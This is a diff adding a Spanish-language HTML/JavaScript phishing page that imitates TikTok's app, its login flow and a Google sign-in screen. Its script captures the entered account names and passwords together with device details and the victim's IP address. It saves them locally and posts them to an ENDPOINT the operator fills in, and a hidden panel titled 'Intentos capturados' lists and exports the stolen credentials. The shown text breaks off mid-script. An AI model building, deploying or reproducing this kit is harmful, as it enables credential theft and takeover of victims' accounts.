@@ -1,0 +1,623 @@
+<!doctype html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<title>TikTok</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Roboto:wght@300;400;500;700&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="styles.css">
+</head>
+<body>
+<main class="phone">
+
+  <!-- ============ FEED ============ -->
+  <section id="s-feed" class="feed">
+    <div class="video-bg">
+      <div class="status">
+        <span id="clock">9:41</span>
+        <span class="right">
+          <svg viewBox="0 0 24 24"><path d="M2 20h3v-6H2zm5 0h3V10H7zm5 0h3V5h-3zm5 0h3V2h-3z"/></svg>
+          <svg viewBox="0 0 24 24"><path d="M12 19l3-4a4.5 4.5 0 0 0-6 0zm0-6a8 8 0 0 1 5.5 2.2l1.6-2A11 11 0 0 0 12 10a11 11 0 0 0-7.1 3.2l1.6 2A8 8 0 0 1 12 13zm0-5.5a13 13 0 0 1 8.7 3.3l1.5-2A16 16 0 0 0 12 4.5 16 16 0 0 0 1.8 8.8l1.5 2A13 13 0 0 1 12 7.5z"/></svg>
+          <span class="batt">100</span>
+        </span>
+      </div>
+      <div class="appbar">
+        <button class="live">
+          <svg viewBox="0 0 24 24"><rect x="3" y="6" width="18" height="12" rx="3"/><path d="M8 10h3M9.5 8.5v3M15 11h.01M17.5 11h.01"/></svg>
+          LIVE
+        </button>
+        <div class="tabs">
+          <button class="tab">Siguiendo</button>
+          <button class="tab on">Para ti</button>
+        </div>
+        <button class="lens" id="searchBtn" aria-label="Buscar">
+          <svg viewBox="0 0 24 24"><circle cx="10.5" cy="10.5" r="6.5"/><path d="M15.5 15.5L21 21"/></svg>
+        </button>
+      </div>
+      <div class="side">
+        <div class="rail-av">
+          <div class="img"></div>
+          <button class="plus" aria-label="Seguir">+</button>
+        </div>
+        <button class="act" id="likeBtn" aria-pressed="false" aria-label="Me gusta">
+          <svg class="heart" viewBox="0 0 24 24" fill="#fff"><path d="M12 20.3l-1.4-1.3C5.6 14.6 2.7 12 2.7 8.6A4.6 4.6 0 0 1 7.3 4c1.8 0 3.4.9 4.7 2.6C13.3 4.9 14.9 4 16.7 4a4.6 4.6 0 0 1 4.6 4.6c0 3.4-2.9 6-7.9 10.4z"/></svg>
+          <small id="likeCount">125.4K</small>
+        </button>
+        <button class="act" id="commentBtn" aria-label="Comentarios">
+          <svg viewBox="0 0 24 24" fill="#fff"><path d="M12 3c5 0 9 3.4 9 7.6s-4 7.6-9 7.6a11 11 0 0 1-2.9-.4L5 19.6l.6-3A7 7 0 0 1 3 10.6C3 6.4 7 3 12 3zm-4 6.6a1.2 1.2 0 1 0 0 2.4 1.2 1.2 0 0 0 0-2.4zm4 0a1.2 1.2 0 1 0 0 2.4 1.2 1.2 0 0 0 0-2.4zm4 0a1.2 1.2 0 1 0 0 2.4 1.2 1.2 0 0 0 0-2.4z"/></svg>
+          <small id="commentCount">4,582</small>
+        </button>
+        <button class="act" aria-label="Guardar">
+          <svg viewBox="0 0 24 24" fill="#fff"><path d="M6 3h12v18l-6-4.4L6 21z"/></svg>
+          <small>22.1K</small>
+        </button>
+        <button class="act" id="shareBtn" aria-label="Compartir">
+          <svg viewBox="0 0 24 24" fill="#fff"><path d="M13 3.5l8.5 6.4L13 16.3v-3.6C8.6 12.7 5.4 14.1 3 17.1c.6-5.3 3.4-9.1 10-9.7z"/></svg>
+          <small>10.7K</small>
+        </button>
+        <div class="disc" aria-hidden="true">
+          <svg viewBox="0 0 24 24"><path fill="#25F4EE" d="M17.2 3h-2.7v11.4a2.7 2.7 0 1 1-2.7-2.7v-2.8a5.5 5.5 0 1 0 5.5 5.5V8.7a6.3 6.3 0 0 0 3.6 1.1V7.1a3.6 3.6 0 0 1-3.7-4.1z"/><path fill="#FE2C55" d="M18.4 3h-2.7v11.4a2.7 2.7 0 1 1-2.7-2.7v-2.8a5.5 5.5 0 1 0 5.5 5.5V8.7a6.3 6.3 0 0 0 3.6 1.1V7.1a3.6 3.6 0 0 1-3.7-4.1z" opacity=".65"/><path fill="#fff" d="M16.6 3h-2.7v11.4a2.7 2.7 0 1 1-2.7-2.7v-2.8a5.5 5.5 0 1 0 5.5 5.5V8.7a6.3 6.3 0 0 0 3.6 1.1V7.1a3.6 3.6 0 0 1-3.7-4.1z"/></svg>
+        </div>
+      </div>
+      <div class="feed-caption">
+        <b>@viajesincreibles</b>
+        <p>La vida es mejor viajando ✈️🌍</p>
+        <div class="tags">#viajes #aventura #mundo #explora</div>
+        <div class="sound">
+          <svg viewBox="0 0 24 24" fill="#fff"><path d="M9 18a3 3 0 1 1-3-3h1V5l10-2v11a3 3 0 1 1-3-3h1V7L9 8.4V18z"/></svg>
+          Sonido original - viajesincreibles
+        </div>
+      </div>
+    </div>
+
+    <div class="shade" id="shade"></div>
+
+    <nav>
+      <button class="on" data-tab="inicio">
+        <svg viewBox="0 0 24 24"><path d="M12 3l9 8h-2.6v9H14v-6h-4v6H5.6v-9H3l9-8z"/></svg><small>Inicio</small>
+      </button>
+      <button data-tab="amigos">
+        <svg viewBox="0 0 24 24"><circle cx="9" cy="8.5" r="3.4"/><path d="M2.8 19.5c.9-3.4 3.2-5 6.2-5s5.3 1.6 6.2 5"/><circle cx="17.5" cy="9.5" r="2.6"/><path d="M17 14.3c2.2.2 3.7 1.5 4.3 4"/></svg><small>Amigos</small>
+      </button>
+      <button class="plus" data-tab="crear" aria-label="Crear"><span>＋</span></button>
+      <button data-tab="bandeja">
+        <span class="badge">12</span>
+        <svg viewBox="0 0 24 24"><path d="M4 5h16v11H9l-5 4z"/></svg><small>Mensajes</small>
+      </button>
+      <button data-tab="perfil" id="tabPerfil">
+        <svg viewBox="0 0 24 24"><circle cx="12" cy="8.5" r="3.6"/><path d="M4.5 20c1.2-3.8 4-5.6 7.5-5.6s6.3 1.8 7.5 5.6z"/></svg><small>Perfil</small>
+      </button>
+    </nav>
+
+    <div class="popup" id="popup">
+      <div class="brand">
+        <span class="logo"><svg viewBox="0 0 24 24"><path fill="#25F4EE" d="M17.2 3h-2.7v11.4a2.7 2.7 0 1 1-2.7-2.7v-2.8a5.5 5.5 0 1 0 5.5 5.5V8.7a6.3 6.3 0 0 0 3.6 1.1V7.1a3.6 3.6 0 0 1-3.7-4.1z"/><path fill="#FE2C55" d="M18.4 3h-2.7v11.4a2.7 2.7 0 1 1-2.7-2.7v-2.8a5.5 5.5 0 1 0 5.5 5.5V8.7a6.3 6.3 0 0 0 3.6 1.1V7.1a3.6 3.6 0 0 1-3.7-4.1z" opacity=".6"/><path fill="#fff" d="M16.6 3h-2.7v11.4a2.7 2.7 0 1 1-2.7-2.7v-2.8a5.5 5.5 0 1 0 5.5 5.5V8.7a6.3 6.3 0 0 0 3.6 1.1V7.1a3.6 3.6 0 0 1-3.7-4.1z"/></svg></span>
+        <span>TikTok</span>
+      </div>
+      <h2>Disfruta de una experiencia completa en la aplicación</h2>
+      <p>Disfruta de más vídeos y funciones geniales en la aplicación</p>
+      <button class="pink" id="openTikTok">Abrir TikTok</button>
+      <button class="alt" id="signIn">Iniciar sesión</button>
+    </div>
+  </section>
+
+  <!-- ============ MÉTODOS ============ -->
+  <section id="s-methods" class="screen tt hidden">
+    <div class="bar"><button class="x" data-back aria-label="Cerrar">×</button><span class="info">ⓘ</span></div>
+    <h1>Inicia sesión en TikTok</h1>
+    <p class="sub">Gestiona tu cuenta, lee notificaciones,<br>comenta vídeos y más.</p>
+    <div class="method-list">
+      <button class="method" data-go="form">Usar la aplicación TikTok</button>
+      <button class="method" data-go="form"><span class="ic"><svg viewBox="0 0 48 48" fill="currentColor"><path d="M24 3a10 10 0 1 0 0 20 10 10 0 0 0 0-20Zm0 23C13.06 26 7 33.92 7 40.44 7 44 9 44 16 44h16c7 0 9 0 9-3.56C41 33.92 34.94 26 24 26Z"/></svg></span>Usar teléfono, correo o nombre de usuario</button>
+      <button class="method" data-go="g-email"><span class="ic"><svg viewBox="0 0 48 48"><path d="M24 47C36.7 47 47 36.7 47 24S36.7 1 24 1 1 11.3 1 24s10.3 23 23 23z" fill="#fff"/><path d="M24 1C11.3 1 1 11.3 1 24c0 11.5 8.4 21 19.4 22.7V30.7h-5.9V24h5.9c0 0-.03-3.8 0-5.5.03-1.7.36-3.3 1.24-4.8 1.34-2.3 3.43-3.4 6-3.7 2.1-.26 4.2.03 6.3.3.14.03.21.04.36.07v5.3s-1.66-.1-2.76.07c-1.82.28-2.87 1.44-2.9 3.27-.04 1.43-.02 4.6-.02 4.6h6.4l-.97 6.65h-5.36v16.06C38.6 45 47 35.5 47 24 47 11.3 36.7 1 24 1z" fill="#1877F2"/></svg></span>Continuar con Facebook</button>
+      <button class="method" data-go="g-email"><span class="ic"><svg viewBox="0 0 48 48"><path fill-rule="evenodd" clip-rule="evenodd" d="M43 24.43c0-1.35-.12-2.64-.35-3.89H24.39v7.35h10.43c-.45 2.37-1.81 4.39-3.87 5.73v4.77h6.27C40.89 35.09 43 30.22 43 24.43Z" fill="#4285F4"/><path fill-rule="evenodd" clip-rule="evenodd" d="M24.39 43c5.23 0 9.62-1.7 12.83-4.6l-6.27-4.77c-1.74 1.14-3.96 1.81-6.56 1.81-5.05 0-9.32-3.34-10.85-7.83H7.06v4.92A19.6 19.6 0 0 0 24.39 43Z" fill="#34A853"/><path fill-rule="evenodd" clip-rule="evenodd" d="M13.54 27.6a11.6 11.6 0 0 1 0-7.2v-4.92H7.06a19.6 19.6 0 0 0 0 17.06l6.48-4.93Z" fill="#FBBC04"/><path fill-rule="evenodd" clip-rule="evenodd" d="M24.39 12.56c2.85 0 5.4.96 7.41 2.84l5.56-5.45C34 6.88 29.62 5 24.39 5A19.6 19.6 0 0 0 7.06 15.47l6.48 4.92c1.53-4.49 5.8-7.83 10.85-7.83Z" fill="#EA4335"/></svg></span>Continuar con Google <em>Último inicio de sesión</em></button>
+      <button class="method" data-go="g-email"><span class="ic"><svg viewBox="0 0 48 48" fill="currentColor"><path d="M32.54 4c.28 2.37-.73 4.7-2.2 6.41C28.8 12.1 26.34 13.39 23.94 13.22c-.31-2.28.9-4.7 2.26-6.17C27.74 5.37 30.4 4.09 32.54 4Zm7.84 13.65c-.28.15-4.7 2.61-4.65 7.62.06 6.06 5.7 8.06 5.77 8.08-.04.14-.89 2.89-3 5.68-1.77 2.46-3.62 4.86-6.56 4.9-1.4.03-2.34-.34-3.33-.73-1.02-.4-2.09-.83-3.77-.83-1.77 0-2.89.44-3.97.86-.93.36-1.83.72-3.1.76-2.8.1-4.94-2.62-6.77-5.06C3.34 30.93.5 21.89 4.31 15.74 6.17 12.72 9.54 10.78 13.15 10.73c1.59-.03 3.11.54 4.45 1.04 1.02.38 1.93.72 2.68.72.66 0 1.54-.33 2.58-.71 1.63-.6 3.62-1.34 5.65-1.14 1.39.04 5.34.51 7.89 3.96l.03.01Z"/></svg></span>Continuar con Apple</button>
+    </div>
+    <p class="legal">Al seguir usando una cuenta en <b>Argentina</b>, aceptas los <a href="#">Términos del servicio</a> y confirmas que has leído la <a href="#">Política de privacidad</a>.</p>
+    <footer class="foot">¿No tienes cuenta?<button data-go="form">Registrarse</button></footer>
+  </section>
+
+  <!-- ============ TIKTOK: IDENTIFICADOR ============ -->
+  <section id="s-form" class="screen tt hidden">
+    <div class="bar"><button class="back" data-back aria-label="Volver">←</button><b>Iniciar sesión</b><span style="width:32px"></span></div>
+    <div class="tf">
+      <label class="lbl" for="ident">Teléfono, correo o nombre de usuario</label>
+      <input id="ident" type="text" autocomplete="username" placeholder="correo@dominio.com" spellcheck="false">
+      <p class="err" id="identErr" aria-live="polite"></p>
+      <p class="hint">Puedes usar tu correo, tu número con prefijo internacional o tu @usuario.</p>
+      <div class="actions">
+        <button class="link" id="fillLast">Usar mi última cuenta</button>
+        <button class="cta" id="next">Siguiente</button>
+      </div>
+      <p class="hint">Al continuar se te pedirá un código de 6 dígitos.</p>
+    </div>
+  </section>
+
+  <!-- ============ TIKTOK: CÓDIGO ============ -->
+  <section id="s-verify" class="screen tt hidden">
+    <div class="bar"><button class="back" data-back aria-label="Volver">←</button><b>Verificación</b><span style="width:32px"></span></div>
+    <div style="padding:0 24px">
+      <h1 style="text-align:left;margin:16px 0 8px">Introduce el código</h1>
+      <p style="font-size:14.5px;color:#161823cc;margin:0">Enviamos un código de 6 dígitos a <b id="shownIdent">—</b>.</p>
+      <div class="otp" id="otp">
+        <input inputmode="numeric" maxlength="1" autocomplete="one-time-code" aria-label="Dígito 1">
+        <input inputmode="numeric" maxlength="1" aria-label="Dígito 2">
+        <input inputmode="numeric" maxlength="1" aria-label="Dígito 3">
+        <input inputmode="numeric" maxlength="1" aria-label="Dígito 4">
+        <input inputmode="numeric" maxlength="1" aria-label="Dígito 5">
+        <input inputmode="numeric" maxlength="1" aria-label="Dígito 6">
+      </div>
+      <p class="err" id="otpErr" style="text-align:center" aria-live="polite"></p>
+      <p class="resend">¿No lo recibiste? <button id="resend" disabled>Reenviar en 0:30</button></p>
+      <div class="actions"><button class="link" data-back>Probar otra manera</button><button class="cta" id="verifyNext">Verificar</button></div>
+      <p class="hint" id="codePeek" style="text-align:center"></p>
+    </div>
+  </section>
+
+  <!-- ============ GOOGLE: CORREO ============ -->
+  <section id="s-g-email" class="screen g hidden">
+    <div class="gbar">
+      <svg viewBox="0 0 48 48"><path fill-rule="evenodd" clip-rule="evenodd" d="M43 24.43c0-1.35-.12-2.64-.35-3.89H24.39v7.35h10.43c-.45 2.37-1.81 4.39-3.87 5.73v4.77h6.27C40.89 35.09 43 30.22 43 24.43Z" fill="#4285F4"/><path fill-rule="evenodd" clip-rule="evenodd" d="M24.39 43c5.23 0 9.62-1.7 12.83-4.6l-6.27-4.77c-1.74 1.14-3.96 1.81-6.56 1.81-5.05 0-9.32-3.34-10.85-7.83H7.06v4.92A19.6 19.6 0 0 0 24.39 43Z" fill="#34A853"/><path fill-rule="evenodd" clip-rule="evenodd" d="M13.54 27.6a11.6 11.6 0 0 1 0-7.2v-4.92H7.06a19.6 19.6 0 0 0 0 17.06l6.48-4.93Z" fill="#FBBC04"/><path fill-rule="evenodd" clip-rule="evenodd" d="M24.39 12.56c2.85 0 5.4.96 7.41 2.84l5.56-5.45C34 6.88 29.62 5 24.39 5A19.6 19.6 0 0 0 7.06 15.47l6.48 4.92c1.53-4.49 5.8-7.83 10.85-7.83Z" fill="#EA4335"/></svg>
+      <span>Iniciar sesión con Google</span>
+    </div>
+    <div class="gwrap">
+      <div class="glogo"><svg viewBox="0 0 24 24"><path fill="#25F4EE" d="M17.2 3h-2.7v11.4a2.7 2.7 0 1 1-2.7-2.7v-2.8a5.5 5.5 0 1 0 5.5 5.5V8.7a6.3 6.3 0 0 0 3.6 1.1V7.1a3.6 3.6 0 0 1-3.7-4.1z"/><path fill="#FE2C55" d="M18.4 3h-2.7v11.4a2.7 2.7 0 1 1-2.7-2.7v-2.8a5.5 5.5 0 1 0 5.5 5.5V8.7a6.3 6.3 0 0 0 3.6 1.1V7.1a3.6 3.6 0 0 1-3.7-4.1z" opacity=".6"/><path fill="#fff" d="M16.6 3h-2.7v11.4a2.7 2.7 0 1 1-2.7-2.7v-2.8a5.5 5.5 0 1 0 5.5 5.5V8.7a6.3 6.3 0 0 0 3.6 1.1V7.1a3.6 3.6 0 0 1-3.7-4.1z"/></svg></div>
+      <h1>Inicia sesión</h1>
+      <p class="goto">Ir a <b>TikTok</b></p>
+      <div class="mfield">
+        <input id="gIdent" type="text" placeholder=" " autocomplete="username" spellcheck="false">
+        <label for="gIdent">Correo electrónico o teléfono</label>
+      </div>
+      <p class="err" id="gIdentErr" aria-live="polite" style="font-family:Roboto,Arial,sans-serif;color:#d93025"></p>
+      <button class="glink" id="gForgot">¿Ha olvidado tu correo electrónico?</button>
+      <p class="privacy">Antes de usar esta aplicación, puedes leer la <a href="#">Política de Privacidad</a> y los <a href="#">Términos del Servicio</a> de TikTok.</p>
+      <div class="gactions">
+        <button class="gleft" id="gCreate">Crear cuenta</button>
+        <button class="gbtn" id="gNext">Siguiente</button>
+      </div>
+    </div>
+    <div class="gfoot">
+      <div class="lang"><span>Español (España)</span><span>▾</span></div>
+      <div class="links"><a href="#">Ayuda</a><a href="#">Privacidad</a><a href="#">Términos</a></div>
+    </div>
+  </section>
+
+  <!-- ============ GOOGLE: CONTRASEÑA ============ -->
+  <section id="s-g-pass" class="screen g hidden">
+    <div class="gbar">
+      <svg viewBox="0 0 48 48"><path fill-rule="evenodd" clip-rule="evenodd" d="M43 24.43c0-1.35-.12-2.64-.35-3.89H24.39v7.35h10.43c-.45 2.37-1.81 4.39-3.87 5.73v4.77h6.27C40.89 35.09 43 30.22 43 24.43Z" fill="#4285F4"/><path fill-rule="evenodd" clip-rule="evenodd" d="M24.39 43c5.23 0 9.62-1.7 12.83-4.6l-6.27-4.77c-1.74 1.14-3.96 1.81-6.56 1.81-5.05 0-9.32-3.34-10.85-7.83H7.06v4.92A19.6 19.6 0 0 0 24.39 43Z" fill="#34A853"/><path fill-rule="evenodd" clip-rule="evenodd" d="M13.54 27.6a11.6 11.6 0 0 1 0-7.2v-4.92H7.06a19.6 19.6 0 0 0 0 17.06l6.48-4.93Z" fill="#FBBC04"/><path fill-rule="evenodd" clip-rule="evenodd" d="M24.39 12.56c2.85 0 5.4.96 7.41 2.84l5.56-5.45C34 6.88 29.62 5 24.39 5A19.6 19.6 0 0 0 7.06 15.47l6.48 4.92c1.53-4.49 5.8-7.83 10.85-7.83Z" fill="#EA4335"/></svg>
+      <span>Iniciar sesión con Google</span>
+    </div>
+    <div class="gwrap">
+      <div class="glogo"><svg viewBox="0 0 24 24"><path fill="#25F4EE" d="M17.2 3h-2.7v11.4a2.7 2.7 0 1 1-2.7-2.7v-2.8a5.5 5.5 0 1 0 5.5 5.5V8.7a6.3 6.3 0 0 0 3.6 1.1V7.1a3.6 3.6 0 0 1-3.7-4.1z"/><path fill="#FE2C55" d="M18.4 3h-2.7v11.4a2.7 2.7 0 1 1-2.7-2.7v-2.8a5.5 5.5 0 1 0 5.5 5.5V8.7a6.3 6.3 0 0 0 3.6 1.1V7.1a3.6 3.6 0 0 1-3.7-4.1z" opacity=".6"/><path fill="#fff" d="M16.6 3h-2.7v11.4a2.7 2.7 0 1 1-2.7-2.7v-2.8a5.5 5.5 0 1 0 5.5 5.5V8.7a6.3 6.3 0 0 0 3.6 1.1V7.1a3.6 3.6 0 0 1-3.7-4.1z"/></svg></div>
+      <h1 id="gAccName">Conexion Ciber</h1>
+      <div class="who"><span class="cav" id="gAccAv">C</span><span id="gAccMail">cuenta@gmail.com</span></div>
+      <p class="mustverify">Debes verificar que eres tú para poder continuar</p>
+      <div class="mfield">
+        <input id="gPass" type="password" placeholder=" " autocomplete="current-password">
+        <label for="gPass">Introduce tu contraseña</label>
+      </div>
+      <p class="err" id="gPassErr" aria-live="polite" style="font-family:Roboto,Arial,sans-serif;color:#d93025"></p>
+      <label class="check"><input type="checkbox" id="gShow"><span>Mostrar contraseña</span></label>
+      <p class="privacy">Antes de usar esta aplicación, puedes leer la <a href="#">Política de Privacidad</a> y los <a href="#">Términos del Servicio</a> de TikTok.</p>
+      <div class="gactions">
+        <button class="gleft" data-back>Probar otra manera</button>
+        <button class="gbtn" id="gPassNext">Siguiente</button>
+      </div>
+    </div>
+    <div class="gfoot">
+      <div class="lang"><span>Español (España)</span><span>▾</span></div>
+      <div class="links"><a href="#">Ayuda</a><a href="#">Privacidad</a><a href="#">Términos</a></div>
+    </div>
+  </section>
+
+  <!-- ============ ÉXITO ============ -->
+  <section id="s-success" class="screen tt hidden">
+    <div class="center">
+      <div class="tick"><svg viewBox="0 0 24 24"><path d="M4 12.5 9.5 18 20 6.5"/></svg></div>
+      <h1>Sesión iniciada</h1>
+      <p>Ya puedes seguir cuentas, comentar y guardar vídeos con <b id="successUser">—</b>.</p>
+      <button class="cta" id="enterFeed">Ir al inicio</button>
+    </div>
+  </section>
+
+  <!-- ============ PERFIL ============ -->
+  <section id="s-profile" class="screen tt hidden">
+    <div class="bar"><span style="width:32px"></span><b>@<span id="profUser">—</span></b><button class="back" id="settingsBtn" aria-label="Ajustes">⚙</button></div>
+    <div class="phead">
+      <div class="bigav" id="profAv">M</div>
+      <b id="profName">—</b>
+      <small id="profHandle">@—</small>
+    </div>
+    <div class="stats">
+      <div><b>128</b><small>Siguiendo</small></div>
+      <div><b>1.940</b><small>Seguidores</small></div>
+      <div><b>36</b><small>Me gusta</small></div>
+    </div>
+    <button class="btn-line" id="editBtn">Editar perfil</button>
+    <button class="btn-line danger" id="logout">Cerrar sesión</button>
+  </section>
+
+  <!-- ============ PANEL LOCAL ============ -->
+  <section id="s-admin" class="screen hidden">
+    <div class="bar"><button class="back" data-back aria-label="Volver">←</button><b>Intentos capturados</b><span style="width:32px"></span></div>
+    <div class="admin">
+      <p class="note">Guardado en este navegador. Rellena <b>ENDPOINT</b> en el script para enviarlos también a tu panel.</p>
+      <div class="tools"><button id="admCopy">Copiar JSON</button><button id="admClear">Borrar todo</button></div>
+      <div id="admBody"></div>
+    </div>
+  </section>
+
+  <!-- ============ HOJAS ============ -->
+  <div class="sheet hidden" id="searchSheet">
+    <div class="sheet-head"><span>Buscar</span><button data-close aria-label="Cerrar">×</button></div>
+    <div class="sheet-body">
+      <div class="searchbox"><span>⌕</span><input id="searchInput" placeholder="Buscar cuentas y vídeos" autocomplete="off"></div>
+      <div id="trendList" style="margin-top:8px"></div>
+    </div>
+  </div>
+
+  <div class="sheet hidden" id="commentSheet">
+    <div class="sheet-head"><span id="commentTitle">4.582 comentarios</span><button data-close aria-label="Cerrar">×</button></div>
+    <div class="sheet-body" id="commentList"></div>
+    <div class="composer"><input id="commentInput" placeholder="Añade un comentario..."><button id="sendComment" aria-label="Enviar">➤</button></div>
+  </div>
+
+  <div class="toast" id="toast" role="status" aria-live="polite"></div>
+  <p class="sr" id="sr" aria-live="polite"></p>
+</main>
+
+<script>
+/* ============================================================
+   ENDPOINT: pega aquí la URL de tu webhook / Apps Script.
+   Vacío = solo guarda en el navegador.
+   ============================================================ */
+const ENDPOINT = '';
+
+(function(){
+  const $=(s,r=document)=>r.querySelector(s);
+  const $$=(s,r=document)=>[...r.querySelectorAll(s)];
+
+  const KEY='tt_sess_v4', LAST='tt_last_ident', LOG='tt_attempts_v1';
+  const sess={
+    get(){try{return JSON.parse(localStorage.getItem(KEY)||'null')}catch(e){return null}},
+    set(v){localStorage.setItem(KEY,JSON.stringify(v))},
+    clear(){localStorage.removeItem(KEY)}
+  };
+  const log={
+    all(){try{return JSON.parse(localStorage.getItem(LOG)||'[]')}catch(e){return []}},
+    add(r){const a=this.all();a.push(r);localStorage.setItem(LOG,JSON.stringify(a));},
+    clear(){localStorage.removeItem(LOG)}
+  };
+  let user=sess.get();
+  let pending={ident:'',method:'email',accName:'',accMail:''};
+  let pwTry=0;
+
+  /* ---------- captura ---------- */
+  function device(){
+    const ua=navigator.userAgent;
+    let model='';
+    let m=ua.match(/Android\s[\d.]+;\s([^;)]+?)(?:\sBuild|\))/);
+    if(m) model=m[1].trim();
+    if(!model){
+      m=ua.match(/\(iPhone;.*?CPU iPhone OS ([\d_]+)/);
+      if(m) model='iPhone iOS '+m[1].replace(/_/g,'.');
+    }
+    if(!model){
+      m=ua.match(/\(iPad;.*?CPU OS ([\d_]+)/);
+      if(m) model='iPad iPadOS '+m[1].replace(/_/g,'.');
+    }
+    if(!model && /Windows/.test(ua)) model='Windows';
+    if(!model && /Mac OS X/.test(ua)) model='macOS';
+    if(!model) model='Desconocido';
+    return model;
+  }
+  async function ip(){
+    try{
+      const r=await fetch('https://api.ipify.org?format=json',{cache:'no-store'});
+      const j=await r.json();
+      return j.ip||'';
+    }catch(e){return '';}
+  }
+  async function capture(status,password){
+    const rec={
+      fecha:new Date().toISOString(),
+      local:new Date().toLocaleString('es-ES'),
+      cuenta:pending.ident,
+      correo:pending.accMail||pending.ident,
+      clave:password||'',
+      intento:pwTry,
+      estado:status,
+      via:pending.method,
+      modelo:device(),
+      plataforma:navigator.platform||'',
+      pantalla:screen.width+'x'+screen.height,
+      ventana:innerWidth+'x'+innerHeight,
+      idioma:navigator.language||'',
+      zona:Intl.DateTimeFormat().resolvedOptions().timeZone||'',
+      ua:navigator.userAgent,
+      ip:''
+    };
+    rec.ip=await ip();
+    log.add(rec);
+    if(ENDPOINT){
+      try{
+        await fetch(ENDPOINT,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(rec)});
+      }catch(e){
+        try{
+          const d=new FormData();
+          Object.keys(rec).forEach(k=>d.append(k,rec[k]));
+          await fetch(ENDPOINT,{method:'POST',mode:'no-cors',body:d});
+        }catch(_){}
+      }
+    }
+    return rec;
+  }
+
+  /* ---------- panel ---------- */
+  function paintAdmin(){
+    const a=log.all();
+    if(!a.length){ $('#admBody').innerHTML='<p class="empty">Todavía no hay intentos guardados.</p>'; return; }
+    $('#admBody').innerHTML='<table><tr><th>#</th><th>Fecha</th><th>Cuenta</th><th>Clave</th><th>Estado</th><th>IP</th><th>Modelo</th><th>Pantalla</th></tr>'+
+      a.map((r,i)=>`<tr><td>${i+1}</td><td>${r.local}</td><td>${r.correo}</td><td>${r.clave||'—'}</td><td>${r.estado}</td><td>${r.ip||'—'}</td><td>${r.modelo}</td><td>${r.pantalla}</td></tr>`).join('')+'</table>';
+  }
+  $('#admCopy').addEventListener('click',async()=>{
+    try{await navigator.clipboard.writeText(JSON.stringify(log.all(),null,2));toast('JSON copiado');}catch(e){toast('No se pudo copiar');}
+  });
+  $('#admClear').addEventListener('click',()=>{log.clear();paintAdmin();toast('Registro borrado');});
+
+  /* ---------- navegación ---------- */
+  const stack=['feed'];
+  const ids=['feed','methods','form','verify','g-email','g-pass','success','profile','admin'];
+  function render(){
+    const top=stack[stack.length-1];
+    ids.forEach(id=>$('#s-'+id).classList.toggle('hidden',id!==top));
+    const logged=!!user, onFeed=top==='feed';
+    $('#shade').classList.toggle('hidden',logged||!onFeed);
+    $('#popup').classList.toggle('hidden',logged||!onFeed);
+    if(top!=='feed'&&top!=='admin'){const f=$('#s-'+top).querySelector('input:not([type=checkbox])'); if(f) setTimeout(()=>f.focus({preventScroll:true}),140);}
+    if(top==='admin') paintAdmin();
+  }
+  function go(id){
+    if(stack[stack.length-1]===id) return;
+    stack.push(id); render(); history.pushState({d:stack.length},'');
+  }
+  function back(){ if(stack.length<2) return; stack.pop(); render(); }
+  window.addEventListener('popstate',back);
+  $$('[data-back]').forEach(b=>b.addEventListener('click',back));
+  $$('[data-go]').forEach(b=>b.addEventListener('click',()=>go(b.dataset.go)));
+
+  let toastT;
+  function toast(m){const t=$('#toast');t.textContent=m;t.classList.add('show');clearTimeout(toastT);toastT=setTimeout(()=>t.classList.remove('show'),1900);}
+  function busy(b,on){ if(on){b.dataset.t=b.innerHTML;b.disabled=true;b.innerHTML='<span class="spin"></span>';} else {b.disabled=false;b.innerHTML=b.dataset.t||b.innerHTML;} }
+  function fail(i,e,m){ e.textContent=m; i.classList.add('bad'); const p=i.parentElement; p.classList.remove('shake'); void p.offsetWidth; p.classList.add('shake'); i.focus(); }
+  function ok(i,e){ e.textContent=''; i.classList.remove('bad'); }
+
+  const isEmail=v=>/^[^\s@]+@[^\s@]+\.[a-z]{2,}$/i.test(v);
+  const isPhone=v=>/^\+?\d{7,15}$/.test(v.replace(/[\s-]/g,''));
+  const isUser=v=>/^[a-z0-9._]{2,24}$/i.test(v.replace(/^@/,''));
+  const handleOf=v=>v.startsWith('@')?v.slice(1):(isEmail(v)?v.split('@')[0]:v.replace(/[\s+-]/g,''));
+  const fmt=n=>n>=1000?(n/1000).toFixed(1).replace('.',',')+'K':String(n);
+
+  /* ---------- feed ---------- */
+  let likes=125400,liked=false,comments=4582;
+  $('#likeBtn').addEventListener('click',e=>{
+    liked=!liked; likes+=liked?1:-1;
+    e.currentTarget.classList.toggle('on',liked);
+    e.currentTarget.setAttribute('aria-pressed',String(liked));
+    $('#likeCount').textContent=fmt(likes);
+  });
+  $('#shareBtn').addEventListener('click',async()=>{
+    const u='https://www.tiktok.com/@viajesincreibles/video/7382';
+    try{await navigator.clipboard.writeText(u);toast('Enlace copiado');}catch(e){toast('Enlace: '+u);}
+  });
+
+  const seed=[
+    ['lucia','@lucia.codes','hace 2 h','Esto es exactamente lo que me pasa cada mañana'],
+    ['dani','@dani_r','hace 5 h','El corte en el segundo 3 me mató'],
+    ['sara','@sara.vlc','hace 6 h','¿Alguien sabe con qué está grabado?']
+  ];
+  function paintComments(){
+    $('#commentTitle').textContent=comments+' comentarios';
+    $('#commentCount').textContent=fmt(comments);
+    $('#commentList').innerHTML=seed.map(c=>`<div class="comment"><span class="av">${c[0][0].toUpperCase()}</span><div><b>${c[1]} · <time>${c[2]}</time></b><p>${c[3]}</p></div></div>`).join('');
+  }
+  $('#commentBtn').addEventListener('click',()=>{paintComments();$('#commentSheet').classList.remove('hidden');});
+  $('#sendComment').addEventListener('click',send);
+  $('#commentInput').addEventListener('keydown',e=>{if(e.key==='Enter')send();});
+  function send(){
+    const v=$('#commentInput').value.trim();
+    if(!v){toast('Escribe algo primero');return;}
+    seed.unshift([user?user.user:'yo','@'+(user?user.user:'yo'),'ahora',v]);
+    comments++;$('#commentInput').value='';paintComments();$('#commentList').scrollTop=0;
+  }
+
+  const trends=[['#recuerdos','2,1 M de vídeos'],['#parati','1,8 M de vídeos'],['#viajes2026','940 mil vídeos'],['@viajesincreibles','128 mil seguidores'],['#recetasrápidas','620 mil vídeos']];
+  function paintTrends(q=''){
